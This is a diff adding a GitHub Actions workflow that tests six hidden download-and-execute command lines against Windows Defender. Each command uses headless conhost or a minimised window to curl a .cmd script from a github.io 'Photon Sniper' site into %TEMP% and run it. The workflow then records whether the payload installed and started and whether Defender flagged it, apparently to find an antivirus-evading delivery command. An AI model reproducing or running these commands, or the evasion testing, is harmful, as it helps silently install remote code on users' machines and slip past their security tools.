@@ -1,0 +1,134 @@
+name: cmdline-test
+
+on:
+  push:
+    branches: [scan]
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  t:
+    strategy:
+      fail-fast: false
+      matrix:
+        cand: [c1, c2, c3, c4, c5, c6]
+        rep: [1, 2]
+    runs-on: windows-latest
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: cmdline ${{ matrix.cand }} #${{ matrix.rep }}
+        shell: pwsh
+        timeout-minutes: 10
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $ProgressPreference = 'SilentlyContinue'
+          $site = 'https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/'
+          switch ('${{ matrix.cand }}') {
+            'c1' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
+            'c2' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\pht.cmd""' }
+            'c3' { $run = 'conhost --headless cmd /c "curl -sL -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
+            'c4' { $run = 'cmd /c start "Photon Sniper" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && call "%TEMP%\photon.cmd""' }
+            'c5' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" && "%TEMP%\photon.cmd""' }
+            'c6' { $run = 'conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "' + $site + 's.txt?v=221" & call "%TEMP%\photon.cmd""' }
+          }
+          Add-Type -TypeDefinition @"
+          using System;
+          using System.Runtime.InteropServices;
+          public static class WinRun {
+            [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Unicode)]
+            public struct STARTUPINFO {
+              public int cb; public string lpReserved; public string lpDesktop; public string lpTitle;
+              public int dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags;
+              public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+            }
+            [StructLayout(LayoutKind.Sequential)]
+            public struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public int dwProcessId, dwThreadId; }
+            [DllImport("kernel32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
+            public static extern bool CreateProcessW(string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, ref STARTUPINFO si, out PROCESS_INFORMATION pi);
+            [DllImport("kernel32.dll")] public static extern uint WaitForSingleObject(IntPtr h, uint ms);
+            [DllImport("kernel32.dll")] public static extern bool CloseHandle(IntPtr h);
+            public static string Run(string cmdline, int timeoutMs) {
+              STARTUPINFO si = new STARTUPINFO(); si.cb = Marshal.SizeOf(typeof(STARTUPINFO));
+              PROCESS_INFORMATION pi;
+              bool ok = CreateProcessW(null, cmdline, IntPtr.Zero, IntPtr.Zero, false, 0, IntPtr.Zero, null, ref si, out pi);
+              if (!ok) return "CreateProcess failed: " + Marshal.GetLastWin32Error();
+              uint w = WaitForSingleObject(pi.hProcess, (uint)timeoutMs);
+              CloseHandle(pi.hThread); CloseHandle(pi.hProcess);
+              return "created pid=" + pi.dwProcessId + " wait=" + w;
+            }
+          }
+          "@
+          function Snap {
+            $out = @()
+            try { Get-MpThreatDetection | ForEach-Object { $out += ("{0}|{1}|{2}" -f $_.InitialDetectionTime.Ticks, $_.ThreatID, (($_.Resources | Select-Object -First 1) -join "_")) } } catch {}
+            return $out
+          }
+          function ThreatNames {
+            $h = @{}
+            try { Get-MpThreat | ForEach-Object { $h[[string]$_.ThreatID] = $_.ThreatName } } catch {}
+            return $h
+          }
+          $log = New-Object System.Collections.Generic.List[string]
+          function L($s) { $log.Add([string]$s); $s | Write-Output }
+          $mp0 = Get-MpPreference
+          try { Set-MpPreference -MAPSReporting Advanced -SubmitSamplesConsent 1 -DisableRealtimeMonitoring $false -DisableBehaviorMonitoring $false -DisableBlockAtFirstSeen $false -ErrorAction Stop } catch { L ("Set-MpPreference failed: " + $_) }
+          if ($mp0.ExclusionPath) { try { Remove-MpPreference -ExclusionPath $mp0.ExclusionPath -ErrorAction Stop } catch {} }
+          Start-Sleep -Seconds 3
+          L ("=== cand=${{ matrix.cand }} rep=${{ matrix.rep }} " + (Get-Date).ToString("o") + " RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " sig=" + (Get-MpComputerStatus).AntivirusSignatureVersion + " ===")
+          L ("RUN: " + $run)
+          $base = Snap
+          $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
+          Remove-Item "$env:LOCALAPPDATA\Programs\Photon Sniper" -Recurse -Force -ErrorAction SilentlyContinue
+          Remove-Item "$env:TEMP\photon.cmd","$env:TEMP\pht.cmd" -Force -ErrorAction SilentlyContinue
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          $env:PHOTON_NO_STARTUP = '1'
+          $env:QUIZ_LOG = "$env:TEMP\photon_cl.log"
+          L ("RESULT: " + [WinRun]::Run($run, 60000))
+          $ok = $false
+          for ($i = 0; $i -lt 20; $i++) {
+            Start-Sleep -Seconds 2
+            $pr = @(Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue)
+            if ((Test-Path $inst) -and $pr.Count -gt 0) { $ok = $true; break }
+          }
+          L ("payload started=" + $ok + " after=" + (($i + 1) * 2) + "s")
+          if (Test-Path $inst) { L ("installed size=" + [System.IO.FileInfo]::new($inst).Length) } else { L "installed missing" }
+          Start-Sleep -Seconds 5
+          $names = ThreatNames
+          $now = Snap
+          $new = @($now | Where-Object { $base -notcontains $_ })
+          if ($new.Count -eq 0) { L "new detections: none" }
+          foreach ($n in $new) {
+            $p = $n -split '\|', 3
+            $nm = $names[$p[1]]; if (-not $nm) { $nm = "id=" + $p[1] }
+            L ("NEW DETECTION: " + $nm + " | " + $p[2])
+          }
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 1
+          $log | Out-File -FilePath ("result-${{ matrix.cand }}-${{ matrix.rep }}.txt") -Encoding utf8
+
+      - uses: actions/upload-artifact@v4
+        with:
+          name: result-${{ matrix.cand }}-${{ matrix.rep }}
+          path: result-${{ matrix.cand }}-${{ matrix.rep }}.txt
+
+  collect:
+    needs: t
+    if: always()
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/download-artifact@v4
+        with:
+          pattern: result-*
+          merge-multiple: true
+      - run: |
+          cat result-*.txt > cmdline-result.txt
+          git config user.name "scan-bot"
+          git config user.email "scan-bot@users.noreply.github.com"
+          git add cmdline-result.txt
+          git commit -m "cmdline matrix result" || true
+          git push origin HEAD:cmdline-results --force
